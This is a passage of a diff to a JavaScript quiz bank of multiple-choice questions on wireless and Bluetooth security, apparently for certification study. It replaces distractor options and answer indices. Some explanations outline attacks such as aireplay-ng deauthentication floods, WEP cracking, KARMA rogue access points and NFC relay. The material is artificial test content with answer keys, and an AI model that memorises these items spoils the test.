+     "note": "KRACK targets the 4-way handshake by tricking a client into reinstalling an already-in-use key, resetting message numbers and nonces.",
+     "id_options": [
       "KRACK (Key Reinstallation Attack)",
       "Beacon Frame",
       "Advanced Encryption Standard (AES)",
       "900 MHz"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "KRACK targets the 4-way handshake by tricking a client into reinstalling an already-in-use key, resetting message numbers and nonces."
+     ]
     },
     {
      "number": 75,
@@ -19330,13 +21200,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Client Isolation / Wireless Station Isolation",
-      "Orthogonal Frequency-Division Multiple Access (OFDMA)",
-      "802.11ac",
-      "48-bit"
+      "MAC Address Filtering",
+      "WPS Push Button",
+      "SSID Broadcast Hiding"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Client Isolation blocks client-to-client traffic on the same AP, preventing lateral movement."
+     "note": "Client Isolation blocks client-to-client traffic on the same AP, preventing lateral movement.",
+     "id_options": [
+      "Client Isolation / Wireless Station Isolation",
+      "Orthogonal Frequency-Division Multiple Access (OFDMA)",
+      "802.11ac",
+      "48-bit"
+     ]
     },
     {
      "number": 76,
@@ -19345,14 +21221,20 @@ window.DESCRIPTION_SOURCE = {
       "What 802.11 management frame is continuously broadcast by an Access Point to announce its presence, SSID, supported data rates, and encryption capabilities?"
      ],
      "options": [
+      "Association Request Frame",
+      "Beacon Frame",
+      "Deauthentication Frame",
+      "Probe Request Frame"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Beacon frames are periodically sent by APs to announce the network's existence and parameters.",
+     "id_options": [
       "Beacon Frame",
       "6 GHz Band",
       "Frequency-hopping spread spectrum (FHSS)",
       "802.11n"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Beacon frames are periodically sent by APs to announce the network's existence and parameters."
+     ]
     },
     {
      "number": 77,
@@ -19361,14 +21243,20 @@ window.DESCRIPTION_SOURCE = {
       "What wireless attack vector involves jamming or flooding radio frequencies with noise to disrupt all wireless communications within a facility?"
      ],
      "options": [
+      "War Driving",
+      "MAC Spoofing",
+      "Evil Twin Attack",
+      "Wireless Signal Jamming (DoS)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "RF Jamming floods wireless channels with noise or interference, causing a Denial of Service for all 802.11 devices.",
+     "id_options": [
       "Wireless Signal Jamming (DoS)",
       "AES (Advanced Encryption Standard)",
       "DSSS",
       "Bandwidth"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "RF Jamming floods wireless channels with noise or interference, causing a Denial of Service for all 802.11 devices."
+     ]
     },
     {
      "number": 78,
@@ -19377,14 +21265,20 @@ window.DESCRIPTION_SOURCE = {
       "What primary operational enhancement does the IEEE 802.11ax (Wi-Fi 6) standard introduce over 802.11ac to improve multi-user throughput in congested environments?"
      ],
      "options": [
+      "Direct-Sequence Spread Spectrum (DSSS)",
+      "Frequency-Hopping Spread Spectrum (FHSS)",
+      "Complementary Code Keying (CCK)",
+      "Orthogonal Frequency-Division Multiple Access (OFDMA)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "OFDMA subdivides wireless frequency channels into smaller sub-carriers (Resource Units), allowing an access point to communicate simultaneously with multiple client devices on the same channel, drastically reducing latency and contention in high-density enterprise environments.",
+     "id_options": [
       "Orthogonal Frequency-Division Multiple Access (OFDMA)",
       "Kismet",
       "802.11d",
       "Frequency-hopping spread spectrum (FHSS)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "OFDMA subdivides wireless frequency channels into smaller sub-carriers (Resource Units), allowing an access point to communicate simultaneously with multiple client devices on the same channel, drastically reducing latency and contention in high-density enterprise environments."
+     ]
     },
     {
      "number": 79,
@@ -19393,14 +21287,20 @@ window.DESCRIPTION_SOURCE = {
       "Which 802.11 frame type is responsible for establishing initial radio associations, beaconing network availability, and requesting authentication?"
      ],
      "options": [
+      "Data Frames",
+      "Management Frames",
+      "Extension Frames",
+      "Control Frames"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "802.11 frames are divided into three functional categories: Management frames (subtypes include Beacon, Probe Request/Response, Association, and Deauthentication), Control frames (RTS, CTS, ACK), and Data frames (carrying payload). Management frames are unencrypted by default in legacy WPA2 unless 802.11w is enforced.",
+     "id_options": [
       "Management Frames",
       "802.11d",
       "11 Mbps",
       "Lightweight EAP (LEAP)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "802.11 frames are divided into three functional categories: Management frames (subtypes include Beacon, Probe Request/Response, Association, and Deauthentication), Control frames (RTS, CTS, ACK), and Data frames (carrying payload). Management frames are unencrypted by default in legacy WPA2 unless 802.11w is enforced."
+     ]
     },
     {
      "number": 80,
@@ -19409,14 +21309,20 @@ window.DESCRIPTION_SOURCE = {
       "In 2.4 GHz 802.11b/g/n wireless deployments in North America, which three channels are considered non-overlapping?"
      ],
      "options": [
+      "Channels 1, 5, and 9",
+      "Channels 1, 6, and 11",
+      "Channels 3, 8, and 11",
+      "Channels 2, 7, and 12"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Each 2.4 GHz channel occupies 20 MHz or 22 MHz of spectral width, but channel center frequencies are spaced only 5 MHz apart. Channels 1 (2412 MHz), 6 (2437 MHz), and 11 (2462 MHz) are the only three channels that do not overlap, preventing co-channel and adjacent-channel radio interference.",
+     "id_options": [
       "Global System for Mobile Communications (GSM)",
       "Wired Equivalent Privacy (WEP)",
       "Direct-sequence Spread Spectrum (DSSS)",
       "Channels 1, 6, and 11"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Each 2.4 GHz channel occupies 20 MHz or 22 MHz of spectral width, but channel center frequencies are spaced only 5 MHz apart. Channels 1 (2412 MHz), 6 (2437 MHz), and 11 (2462 MHz) are the only three channels that do not overlap, preventing co-channel and adjacent-channel radio interference."
+     ]
     },
     {
      "number": 81,
@@ -19425,14 +21331,20 @@ window.DESCRIPTION_SOURCE = {
       "What information element inside an 802.11 Beacon frame identifies the unique 48-bit MAC address of the radio interface broadcasting the wireless network?"
      ],
      "options": [
+      "Service Set Identifier (SSID)",
+      "Capability Information Field",
+      "Basic Service Set Identifier (BSSID)",
+      "Traffic Indication Map (TIM)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The BSSID is the hardware MAC address of the access point's wireless radio chip. In contrast, the Service Set Identifier (SSID) is the human-readable network name, and the Extended Service Set Identifier (ESSID) links multiple APs broadcasting the same SSID across a roaming enterprise infrastructure.",
+     "id_options": [
       "900 MHz",
       "Frequency-hopping spread spectrum (FHSS)",
       "Wireless Signal Jamming (DoS)",
       "Basic Service Set Identifier (BSSID)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "The BSSID is the hardware MAC address of the access point's wireless radio chip. In contrast, the Service Set Identifier (SSID) is the human-readable network name, and the Extended Service Set Identifier (ESSID) links multiple APs broadcasting the same SSID across a roaming enterprise infrastructure."
+     ]
     },
     {
      "number": 82,
@@ -19441,14 +21353,20 @@ window.DESCRIPTION_SOURCE = {
       "What legacy symmetric stream cipher designed by Ron Rivest was used in WEP, WPA-TKIP, and SSL 3.0, but is now prohibited due to statistical key-stream biases?"
      ],
      "options": [
+      "RC4 (Rivest Cipher 4)",
+      "ChaCha20",
+      "AES-CTR",
+      "A5/1"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "RC4 is a variable key-size stream cipher. Flaws in its key scheduling algorithm (KSA) and non-randomness in the first several bytes of its keystream leak information, enabling rapid WEP key recovery and browser session decryption (Bar Mitzvah attack).",
+     "id_options": [
       "Temporary Key Integrity Protocol (TKIP)",
       "802.11n",
       "Lightweight EAP (LEAP)",
       "RC4 (Rivest Cipher 4)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "RC4 is a variable key-size stream cipher. Flaws in its key scheduling algorithm (KSA) and non-randomness in the first several bytes of its keystream leak information, enabling rapid WEP key recovery and browser session decryption (Bar Mitzvah attack)."
+     ]
     },
     {
      "number": 83,
@@ -19717,14 +21635,20 @@ window.DESCRIPTION_SOURCE = {
       "What vulnerability standard describes side-channel timing and cache attacks against the WPA3 SAE (Simultaneous Authentication of Equals) handshake?"
      ],
      "options": [
+      "Kr00k Vulnerability",
+      "KRACK Vulnerabilities",
+      "BlueBorne Vulnerabilities",
+      "Dragonblood Vulnerabilities"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Dragonblood refers to vulnerabilities in WPA3 SAE implementation allowing password recovery via side-channel attacks.",
+     "id_options": [
       "CCMP",
       "EAP-TLS (Transport Layer Security)",
       "Dragonblood Vulnerabilities",
       "WPA3-Personal"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Dragonblood refers to vulnerabilities in WPA3 SAE implementation allowing password recovery via side-channel attacks."
+     ]
     },
     {
      "number": 101,
@@ -19733,14 +21657,20 @@ window.DESCRIPTION_SOURCE = {
       "What short-range, low-power wireless mesh network protocol operating on IEEE 802.15.4 specifications is widely used in smart home automation devices?"
      ],
      "options": [
+      "Zigbee",
+      "Wi-Fi HaLow",
+      "LoRaWAN",
+      "NFC"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Zigbee is an IEEE 802.15.4-based specification for high-level communication protocols used to create personal area networks with small, low-power digital radios.",
+     "id_options": [
       "CCMP",
       "EAP-TLS (Transport Layer Security)",
       "WPA",
       "Zigbee"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Zigbee is an IEEE 802.15.4-based specification for high-level communication protocols used to create personal area networks with small, low-power digital radios."
+     ]
     },
     {
      "number": 102,
@@ -19749,14 +21679,20 @@ window.DESCRIPTION_SOURCE = {
       "Which wireless security protocol replaces the personal pre-shared key (PSK) authentication with Simultaneous Authentication of Equals (SAE) and is therefore resistant to offline dictionary attacks?"
      ],
      "options": [
+      "WEP",
+      "WPA3-Personal",
+      "WPA2-Enterprise",
+      "WPA2-Personal"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "WPA2",
       "WEP",
       "WPA3-Personal",
       "Zigbee"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 103,
@@ -19765,14 +21701,20 @@ window.DESCRIPTION_SOURCE = {
       "What fundamental cryptographic flaw in the Wired Equivalent Privacy (WEP) protocol allows attackers to rapidly crack the pre-shared key?"
      ],
      "options": [
+      "A four-way handshake that allows the nonce to be reinstalled.",
+      "Use of a 256-bit AES key that is shared across all stations in plaintext.",
+      "Small 24-bit Initialization Vector (IV) length combined with weak RC4 key scheduling (FMS attack).",
+      "Reliance on SHA-1 hashing of the passphrase without any salt."
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "WEP uses a 24-bit IV transmitted in cleartext. Because there are only 16,777,216 possible IVs, a busy network repeats IVs within hours. Flaws in the RC4 key scheduling algorithm allow tools like aircrack-ng to mathematically reconstruct the master key after capturing roughly 20,000 to 40,000 packets containing weak IVs.",
+     "id_options": [
       "Enable server verification on the client side using 802.1X authentication",
       "HMAC-SHA-384 (384-bit hash message authentication code with the Secure Hash Algorithm)",
       "Counter Mode with Cipher Block Chaining Message Authentication Code Protocol (CCMP) using AES",
       "Small 24-bit Initialization Vector (IV) length combined with weak RC4 key scheduling (FMS attack)."
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "WEP uses a 24-bit IV transmitted in cleartext. Because there are only 16,777,216 possible IVs, a busy network repeats IVs within hours. Flaws in the RC4 key scheduling algorithm allow tools like aircrack-ng to mathematically reconstruct the master key after capturing roughly 20,000 to 40,000 packets containing weak IVs."
+     ]
     },
     {
      "number": 104,
@@ -19782,13 +21724,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "EAP-TLS (Transport Layer Security)",
-      "Dragonblood Vulnerabilities",
-      "WPA2-Enterprise",
-      "WEP"
+      "EAP-FAST (Flexible Authentication via Secure Tunneling)",
+      "PEAP-MSCHAPv2 (Protected EAP)",
+      "EAP-TTLS (Tunneled TLS)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "EAP-TLS provides mutual authentication by requiring an X.509 certificate on both the server and the client. In contrast, EAP-PEAP (Protected EAP) and EAP-TTLS require a certificate only on the server, while the client authenticates using a password or MS-CHAPv2 inside an encrypted TLS tunnel."
+     "note": "EAP-TLS provides mutual authentication by requiring an X.509 certificate on both the server and the client. In contrast, EAP-PEAP (Protected EAP) and EAP-TTLS require a certificate only on the server, while the client authenticates using a password or MS-CHAPv2 inside an encrypted TLS tunnel.",
+     "id_options": [
+      "EAP-TLS (Transport Layer Security)",
+      "Dragonblood Vulnerabilities",
+      "WPA2-Enterprise",
+      "WEP"
+     ]
     },
     {
      "number": 105,
@@ -19797,14 +21745,20 @@ window.DESCRIPTION_SOURCE = {
       "What encryption cipher and protocol suite is mandated by the IEEE 802.11i specification for WPA2?"
      ],
      "options": [
+      "Temporal Key Integrity Protocol (TKIP) using RC4",
+      "Counter Mode with Cipher Block Chaining Message Authentication Code Protocol (CCMP) using AES",
+      "Wired Equivalent Privacy (WEP) using RC4 with CRC-32",
+      "Galois/Counter Mode Protocol (GCMP-256) using AES"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "WPA2 mandates CCMP-AES, which uses the Advanced Encryption Standard (AES) cipher with a 128-bit key in Counter Mode for encryption and Cipher Block Chaining Message Authentication Code (CBC-MAC) for cryptographic packet integrity, fully replacing the vulnerable TKIP-RC4 suite.",
+     "id_options": [
       "Small 24-bit Initialization Vector (IV) length combined with weak RC4 key scheduling (FMS attack).",
       "HMAC-SHA-384 (384-bit hash message authentication code with the Secure Hash Algorithm)",
       "Counter Mode with Cipher Block Chaining Message Authentication Code Protocol (CCMP) using AES",
       "Enable server verification on the client side using 802.1X authentication"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "WPA2 mandates CCMP-AES, which uses the Advanced Encryption Standard (AES) cipher with a 128-bit key in Counter Mode for encryption and Cipher Block Chaining Message Authentication Code (CBC-MAC) for cryptographic packet integrity, fully replacing the vulnerable TKIP-RC4 suite."
+     ]
     },
     {
      "number": 106,
@@ -20517,14 +22471,20 @@ window.DESCRIPTION_SOURCE = {
       "What IEEE 802.11 amendment standard introduces Protected Management Frames (PMF) to defend against spoofed Deauthentication and Disassociation attacks?"
      ],
      "options": [
+      "IEEE 802.11n",
+      "IEEE 802.11i",
+      "IEEE 802.11w",
+      "IEEE 802.11e"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "IEEE 802.11w protects management frames (like Deauth and Disassociation) from spoofing attacks.",
+     "id_options": [
       "Airdecap-ng",
       "WZCook",
       "AP MAC spoofing",
       "IEEE 802.11w"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "IEEE 802.11w protects management frames (like Deauth and Disassociation) from spoofing attacks."
+     ]
     },
     {
      "number": 152,
@@ -20533,14 +22493,20 @@ window.DESCRIPTION_SOURCE = {
       "What interactive script framework automates Evil Twin, Captive Portal, and WPA/WPA2 Enterprise wireless attacks via a bash menu interface?"
      ],
      "options": [
+      "Airgeddon",
+      "Reaver",
+      "Wireshark",
+      "Kismet"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Airgeddon is a multi-use bash script for auditing wireless networks.",
+     "id_options": [
       "Ad-Hoc connection attack",
       "Rogue AP attack",
       "Airgeddon",
       "Honeypot AP Attack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Airgeddon is a multi-use bash script for auditing wireless networks."
+     ]
     },
     {
      "number": 153,
@@ -20549,14 +22515,20 @@ window.DESCRIPTION_SOURCE = {
       "What specific packet injection attack is used by a wireless penetration tester to force an authenticated client to disconnect, thereby capturing the 4-way WPA/WPA2 handshake upon reconnection?"
      ],
      "options": [
+      "ChopChop Attack (aireplay-ng --chopchop)",
+      "802.11 Deauthentication Flood Attack (aireplay-ng --deauth)",
+      "ARP Request Replay Attack (aireplay-ng --arpreplay)",
+      "Fake Authentication Flood Attack (aireplay-ng --fakeauth)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Because standard 802.11 management frames are unencrypted, an attacker can spoof the AP's MAC address and transmit forged Deauthentication management frames to the client. When the client disconnects and immediately attempts to re-associate, the attacker captures the 4-way EAPOL handshake using airodump-ng.",
+     "id_options": [
       "Airdecap-ng",
       "Packetforge-ng",
       "Honeypot AP Attack",
       "802.11 Deauthentication Flood Attack (aireplay-ng --deauth)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Because standard 802.11 management frames are unencrypted, an attacker can spoof the AP's MAC address and transmit forged Deauthentication management frames to the client. When the client disconnects and immediately attempts to re-associate, the attacker captures the 4-way EAPOL handshake using airodump-ng."
+     ]
     },
     {
      "number": 154,
@@ -20565,14 +22537,20 @@ window.DESCRIPTION_SOURCE = {
       "What wireless vulnerability discovered by Mathy Vanhoef allows an attacker within radio range to force nonces to be reused during the 4-way handshake, decrypting Wi-Fi traffic without knowing the pre-shared key?"
      ],
      "options": [
+      "PMKID Dictionary Attack",
+      "Key Reinstallation Attack (KRACK)",
+      "Evil Twin Attack",
+      "WPS Pixie Dust Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "KRACK abuses state-machine flaws in the WPA2 4-way handshake. When Message 3 of the handshake is retransmitted by the AP, a man-in-the-middle attacker replays it to trick the client into reinstalling an already-in-use Pairwise Transient Key (PTK), resetting packet replay counters and nonce state, which enables traffic decryption and packet injection.",
+     "id_options": [
       "CPB-2060B Jammer",
       "Jamming signal attack",
       "Key Reinstallation Attack (KRACK)",
       "Airgeddon"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "KRACK abuses state-machine flaws in the WPA2 4-way handshake. When Message 3 of the handshake is retransmitted by the AP, a man-in-the-middle attacker replays it to trick the client into reinstalling an already-in-use Pairwise Transient Key (PTK), resetting packet replay counters and nonce state, which enables traffic decryption and packet injection."
+     ]
     },
     {
      "number": 155,
@@ -20581,14 +22559,20 @@ window.DESCRIPTION_SOURCE = {
       "What side-channel and timing vulnerability in early WPA3 implementations allows an attacker to recover password information during the Simultaneous Authentication of Equals (SAE) handshake?"
      ],
      "options": [
+      "Dragonblood Vulnerability",
+      "FragAttacks Vulnerability",
+      "KRACK Vulnerability",
+      "Kr00k Vulnerability"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Dragonblood targets the hunting-and-pecking algorithm used in the Dragonfly (SAE) handshake to derive an elliptic curve point from the password. Memory access patterns and non-constant-time computation create timing leaks and cache-based side channels that allow an attacker to perform offline password recovery.",
+     "id_options": [
       "CPB-2660H-A4G Jammer",
       "Dragonblood Vulnerability",
       "Unauthorized Association",
       "802.11 Deauthentication Flood Attack (aireplay-ng --deauth)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Dragonblood targets the hunting-and-pecking algorithm used in the Dragonfly (SAE) handshake to derive an elliptic curve point from the password. Memory access patterns and non-constant-time computation create timing leaks and cache-based side channels that allow an attacker to perform offline password recovery."
+     ]
     },
     {
      "number": 156,
@@ -20597,14 +22581,20 @@ window.DESCRIPTION_SOURCE = {
       "What Wi-Fi attack leverages client Probe Requests to dynamically create fake access points matching whatever network the client is searching for?"
      ],
      "options": [
+      "War Chalking Attack",
+      "KARMA / MANA Attack",
+      "Evil Maid Attack",
+      "PMKID Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Client mobile devices continuously broadcast 802.11 Probe Request frames searching for previously saved Preferred Network Lists (PNLs). In a KARMA attack, an attacker's rogue AP automatically responds to every probe request claiming to be that network, tricking the client into connecting and routing all traffic through the attacker.",
+     "id_options": [
       "Ad-Hoc Connection Attack",
       "KARMA / MANA Attack",
       "WZCook",
       "Airdcloak-ng"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Client mobile devices continuously broadcast 802.11 Probe Request frames searching for previously saved Preferred Network Lists (PNLs). In a KARMA attack, an attacker's rogue AP automatically responds to every probe request claiming to be that network, tricking the client into connecting and routing all traffic through the attacker."
+     ]
     },
     {
      "number": 157,
@@ -20613,14 +22603,20 @@ window.DESCRIPTION_SOURCE = {
       "Which tool in the Aircrack-ng suite is used specifically to put a wireless network interface card (NIC) into monitor mode to sniff all 802.11 traffic?"
      ],
      "options": [
+      "airbase-ng",
+      "aireplay-ng",
+      "airmon-ng",
+      "airodump-ng"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "airmon-ng is a bash script that detects and disables conflicting network manager processes (such as wpa_supplicant and NetworkManager) and converts a physical wireless interface (e.g., wlan0) into a virtual monitor mode interface (e.g., wlan0mon) capable of capturing raw RF packets.",
+     "id_options": [
       "Misconfigured AP Attack",
       "airmon-ng",
       "Ad-Hoc connection attack",
       "802.11 Deauthentication Flood Attack (aireplay-ng --deauth)"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "airmon-ng is a bash script that detects and disables conflicting network manager processes (such as wpa_supplicant and NetworkManager) and converts a physical wireless interface (e.g., wlan0) into a virtual monitor mode interface (e.g., wlan0mon) capable of capturing raw RF packets."
+     ]
     },
     {
      "number": 158,
@@ -21049,14 +23045,20 @@ window.DESCRIPTION_SOURCE = {
       "What attack vector involves an attacker stealing phone contacts, emails, and private photos from a target mobile phone over an unauthenticated Bluetooth connection?"
      ],
      "options": [
+      "Bluesnarfing",
+      "Bluesmacking",
+      "Bluejacking",
+      "BluePrinting"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Bluesnarfing is the unauthorized theft of data from a Bluetooth-enabled device without user knowledge.",
+     "id_options": [
       "NFC Relay Attack",
       "Discoverable mode",
       "Bluesnarfing",
       "Bluesmacking"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Bluesnarfing is the unauthorized theft of data from a Bluetooth-enabled device without user knowledge."
+     ]
     },
     {
      "number": 186,
@@ -21065,14 +23067,20 @@ window.DESCRIPTION_SOURCE = {
       "What key management mechanism introduced in WPA3 replaces the vulnerable WPA2 4-Way PSK Handshake to prevent offline dictionary attacks?"
      ],
      "options": [
+      "Wi-Fi Protected Setup (WPS) PIN Exchange",
+      "Temporal Key Integrity Protocol (TKIP) / Per-Packet Mixing",
+      "Opportunistic Wireless Encryption (OWE) / Open Handshake",
+      "Simultaneous Authentication of Equals (SAE) / Dragonfly Handshake"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "WPA3 uses SAE (based on Dragonfly key exchange) to provide forward secrecy and resist offline dictionary cracking.",
+     "id_options": [
       "Keep sequential key combinations as PINs to pair with devices",
       "Do not accept any unknown or unexpected request for pairing",
       "Simultaneous Authentication of Equals (SAE) / Dragonfly Handshake",
       "Use a VPN for secure connections between Bluetooth devices"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "WPA3 uses SAE (based on Dragonfly key exchange) to provide forward secrecy and resist offline dictionary cracking."
+     ]
     },
     {
      "number": 187,
@@ -21081,14 +23089,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware sniffer platform allows security researchers to capture raw 2.4 GHz Bluetooth RF packets?"
      ],
      "options": [
+      "HackRF Wi-Fi Dongle Lite",
+      "Alfa AWUS036NHA",
+      "Wi-Fi Pineapple Nano",
+      "Ubertooth One"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Ubertooth One is an open-source 2.4 GHz wireless development platform suitable for Bluetooth experimentation and packet sniffing.",
+     "id_options": [
       "Limited discoverable",
       "Man-in-the-Middle/impersonation attack",
       "Ubertooth One",
       "Pairable mode"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Ubertooth One is an open-source 2.4 GHz wireless development platform suitable for Bluetooth experimentation and packet sniffing."
+     ]
     },
     {
      "number": 188,
@@ -21097,14 +23111,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following Bluetooth hacking techniques refers to the theft of information from a wireless device through Bluetooth?"
      ],
      "options": [
+      "Bluesmacking",
+      "Bluebugging",
+      "Bluejacking",
+      "Bluesnarfing"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Bluesnarfing is the unauthorized access of information from a wireless device through a Bluetooth connection, often between phones, desktops, laptops, and PDAs (personal digital assistant).",
+     "id_options": [
       "Object Exchange (OBEX) protocol",
       "Bluesnarfing",
       "Non-pairable mode",
       "Non-discoverable mode"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Bluesnarfing is the unauthorized access of information from a wireless device through a Bluetooth connection, often between phones, desktops, laptops, and PDAs (personal digital assistant)."
+     ]
     },
     {
      "number": 189,
@@ -21113,14 +23133,20 @@ window.DESCRIPTION_SOURCE = {
       "What Bluetooth Low Energy (BLE) architecture component exposes readable and writable 'Services' and 'Characteristics' that are frequently targeted by mobile attackers?"
      ],
      "options": [
+      "Radio Frequency Communication (RFCOMM)",
+      "Generic Attribute Profile (GATT)",
+      "Logical Link Control and Adaptation Protocol (L2CAP)",
+      "Host Controller Interface (HCI)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "GATT defines how two BLE devices transfer data using Services (logical groupings of data) and Characteristics (specific data values like heart rate or battery level). Insecure BLE devices often leave GATT characteristics writable without pairing or authentication, allowing unauthorized tampering.",
+     "id_options": [
       "Bluesnarfing",
       "Bluejacking",
       "Generic Attribute Profile (GATT)",
       "Bluesmacking"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "GATT defines how two BLE devices transfer data using Services (logical groupings of data) and Characteristics (specific data values like heart rate or battery level). Insecure BLE devices often leave GATT characteristics writable without pairing or authentication, allowing unauthorized tampering."
+     ]
     },
     {
      "number": 190,
@@ -21129,14 +23155,20 @@ window.DESCRIPTION_SOURCE = {
       "What attack against Near Field Communication (NFC) and contactless RFID cards involves relaying communication across long distances via two proxy devices to fraudulently execute transactions?"
      ],
      "options": [
+      "NFC Relay Attack",
+      "RFID Cloning of a Static UID",
+      "RFID Jamming Attack",
+      "NFC Data Corruption Attack"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "In an NFC relay attack, one attacker holds an NFC proxy near a victim's contactless card (e.g., in a subway), transmitting the RF communication over Wi-Fi or cellular to a second attacker standing at a Point of Sale (POS) terminal, tricking the terminal into believing the card is physically present.",
+     "id_options": [
       "BlueSniff",
       "Non-discoverable",
       "MAC spoofing attack",
       "NFC Relay Attack"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "In an NFC relay attack, one attacker holds an NFC proxy near a victim's contactless card (e.g., in a subway), transmitting the RF communication over Wi-Fi or cellular to a second attacker standing at a Point of Sale (POS) terminal, tricking the terminal into believing the card is physically present."
+     ]
     },
     {
      "number": 191,
@@ -21512,13 +23544,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Alfa Network AWUS036ACH (Realtek RTL8812AU chipset)",
-      "Dis-encryption when establishing a Bluetooth connection",
-      "AirMagnet WiFi Analyzer PRO",
-      "RFProtect"
+      "Ubertooth One USB radio",
+      "Raspberry Pi Zero onboard Wi-Fi chip",
+      "Intel AX200 internal laptop card"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "The Alfa AWUS036ACH is an industry-standard external USB wireless adapter equipped with dual high-gain antennas and the Realtek RTL8812AU chipset, providing full support for 802.11ac packet injection, monitor mode, and raw frame manipulation in security auditing distributions."
+     "note": "The Alfa AWUS036ACH is an industry-standard external USB wireless adapter equipped with dual high-gain antennas and the Realtek RTL8812AU chipset, providing full support for 802.11ac packet injection, monitor mode, and raw frame manipulation in security auditing distributions.",
+     "id_options": [
+      "Alfa Network AWUS036ACH (Realtek RTL8812AU chipset)",
+      "Dis-encryption when establishing a Bluetooth connection",
+      "AirMagnet WiFi Analyzer PRO",
+      "RFProtect"
+     ]
     },
     {
      "number": 216,
@@ -21527,14 +23565,20 @@ window.DESCRIPTION_SOURCE = {
       "What IEEE standard must an enterprise enable to protect against 802.11 deauthentication and disassociation attacks?"
      ],
      "options": [
+      "IEEE 802.11k (Radio Resource Measurement)",
+      "IEEE 802.11e (Quality of Service - QoS)",
+      "IEEE 802.11w (Protected Management Frames - PMF)",
+      "IEEE 802.11r (Fast BSS Transition)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "IEEE 802.11w encrypts and cryptographically signs unicast and broadcast management frames (such as Deauthentication, Disassociation, and Robust Action frames) using a Broadcast Integrity Protocol (BIP). This prevents attackers from spoofing deauth frames to kick clients off the network.",
+     "id_options": [
       "AirMagnet Planner",
       "Alfa Network AWUS036ACH (Realtek RTL8812AU chipset)",
       "IEEE 802.11w (Protected Management Frames - PMF)",
       "Cisco Adaptive Wireless IPS"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "IEEE 802.11w encrypts and cryptographically signs unicast and broadcast management frames (such as Deauthentication, Disassociation, and Robust Action frames) using a Broadcast Integrity Protocol (BIP). This prevents attackers from spoofing deauth frames to kick clients off the network."
+     ]
     }
    ]
   },
@@ -22258,14 +24302,20 @@ window.DESCRIPTION_SOURCE = {
       "What social engineering attack vector uses fraudulent SMS messages containing malicious links or phone numbers to deceive mobile users into revealing banking credentials?"
      ],
      "options": [
+      "Voice Phishing (Vishing)",
+      "Email Spear Phishing",
+      "SMS Phishing (Smishing)",
+      "QR Code Phishing (Quishing)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Smishing mimics legitimate bank alerts, package delivery notifications, or security verification codes via text message. Clicking the link downloads malicious APK droppers or routes victims to credential harvesting web pages designed to bypass two-factor SMS OTP verification.",
+     "id_options": [
       "Man-in-the-Middle (MITM)",
       "SMS Phishing (Smishing)",
       "Reverse engineering",
       "Weak Input Validation"
-     ],
-     "correct_index": 1,
